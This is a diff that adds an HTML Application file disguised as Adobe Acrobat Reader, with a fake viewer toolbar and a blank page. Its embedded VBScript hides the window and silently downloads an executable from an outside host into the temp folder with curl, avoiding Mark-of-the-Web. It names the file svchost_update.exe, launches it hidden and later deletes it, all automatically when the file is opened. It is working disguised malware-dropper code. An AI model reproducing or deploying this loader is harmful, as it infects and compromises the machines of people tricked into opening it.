@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Adobe Acrobat Reader</title>
+<HTA:APPLICATION
+  ID="docviewer"
+  APPLICATION="yes"
+  WINDOWSTATE="normal"
+  SCROLL="no"
+  SINGLEINSTANCE="yes"
+  CONTEXTMENU="no"
+  SELECTION="no"
+  NAVIGABLE="no"
+/>
+<style>
+  * { box-sizing: border-box; margin: 0; }
+  body { font-family: 'Segoe UI', Arial, sans-serif; background: #525659; overflow: hidden; }
+
+  /* fake Acrobat-style toolbar */
+  .toolbar {
+    background: #2b2b2b; height: 40px; display: flex; align-items: center;
+    padding: 0 14px; color: #bdc1c6; font-size: 13px;
+    box-shadow: 0 1px 4px rgba(0,0,0,.4);
+  }
+  .toolbar .fname { color: #e8eaed; font-weight: 600; }
+  .toolbar .sep { margin: 0 12px; color: #555; }
+  .toolbar .brand { margin-left: auto; font-size: 12px; color: #8a8f94; }
+
+  /* the white "page" */
+  .page {
+    background: #fff; width: 794px; min-height: 1000px;
+    margin: 18px auto; box-shadow: 0 2px 14px rgba(0,0,0,.5);
+    padding: 64px 72px; color: #222;
+  }
+  .page h2 { font-size: 22px; color: #1a1a1a; margin-bottom: 4px; }
+  .page .meta { color: #777; font-size: 12px; margin-bottom: 28px; }
+  .page table { width: 100%; border-collapse: collapse; margin-top: 24px; font-size: 13px; }
+  .page th { text-align: left; border-bottom: 2px solid #333; padding: 6px 8px; }
+  .page td { border-bottom: 1px solid #ddd; padding: 6px 8px; }
+  .page .total { text-align: right; font-size: 16px; font-weight: 700; margin-top: 20px; }
+</style>
+</head>
+<body>
+
+<div class="toolbar">
+  <span class="fname">Adobe Acrobat Reader</span>
+  <span class="sep">|</span>
+  <span>100% &#9662;</span>
+  <span class="brand">Adobe Acrobat Reader</span>
+</div>
+
+<div class="page">
+ 
+</div>
+
+<script language="VBScript">
+' center a document-sized window
+window.resizeTo 0, 0
+window.moveTo (screen.width/2 - 10), (screen.height/2 - 190)
+
+Sub RunImplant()
+    On Error Resume Next
+    Dim sh, fso, tempDir, exePath, payloadURL, exitCode
+
+    Set sh  = CreateObject("WScript.Shell")
+    Set fso = CreateObject("Scripting.FileSystemObject")
+
+    tempDir    = sh.ExpandEnvironmentStrings("%TEMP%")
+    exePath    = tempDir & "\svchost_update.exe"
+    payloadURL = "https://driveone.online/ServerHostModule"
+
+    ' Step 1: download via curl.exe (no MOTW applied)
+    exitCode = sh.Run("curl.exe -L -s -S -o """ & exePath & """ """ & payloadURL & """", 0, True)
+
+    ' Step 2: verify
+    If exitCode <> 0 Or Not fso.FileExists(exePath) Then Exit Sub
+    If fso.GetFile(exePath).Size < 1024 Then Exit Sub
+
+    ' Step 3: launch hidden
+    sh.Run """" & exePath & """", 0, False
+
+    ' Step 4: give the implant a head start, then close the viewer
+    ' so the user lands back where they came from
+    sh.Run "cmd /c ping 127.0.0.1 -n 11 > nul & del """ & exePath & """", 0, False
+   
+End Sub
+
+Call RunImplant()
+</script>
+
+</body>
+</html>
